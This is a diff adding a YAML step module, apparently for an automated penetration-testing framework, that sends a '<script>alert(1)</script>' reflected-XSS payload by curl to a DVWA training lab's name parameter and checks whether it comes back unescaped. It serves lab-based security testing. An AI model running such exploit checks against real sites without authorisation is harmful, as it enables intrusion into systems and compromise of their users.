@@ -1,0 +1,42 @@
+id: dvwa-xss-reflected
+match:
+  goal_type: [exploit]
+  asset_type: [web, app, endpoint, service]
+  prior_state:
+    - dvwa-reachable
+notes: "Reflected XSS via the name parameter on the DVWA Reflected XSS page at {dvwa_base_url}/vulnerabilities/xss_r/. Submits a script payload and reports whether it is reflected unescaped in the response."
+vars:
+  - dvwa_base_url
+  - dvwa_session
+  - dvwa_security
+noise: 3
+entry: none
+reversible: true
+steps:
+  - tool: bash
+    params:
+      command: |
+        set +e
+        base_url="{dvwa_base_url}"
+        session="{dvwa_session}"
+        security="${DVWA_SECURITY:-{dvwa_security}}"
+        security="${security:-low}"
+        
+        # XSS payload
+        payload='<script>alert(1)</script>'
+        encoded=$(printf '%s' "$payload" | jq -sRr @uri 2>/dev/null || printf '%s' "$payload" | sed 's/</%3C/g; s/>/%3E/g')
+        
+        resp=$(curl -sS -m 10 -b "PHPSESSID=$session" \
+          "$base_url/vulnerabilities/xss_r/?name=$encoded&Submit=Submit" 2>/dev/null)
+        
+        # Check if payload is reflected unescaped
+        if echo "$resp" | grep -qF "$payload"; then
+          echo "dvwa_xss=reflected_unescaped payload_works=true"
+        elif echo "$resp" | grep -qi "script"; then
+          echo "dvwa_xss=reflected_escaped payload_works=false"
+        else
+          echo "dvwa_xss=not_reflected payload_works=false"
+        fi
+    needs_llm: false
+    timeout_seconds: 30
+    continue_on_error: true
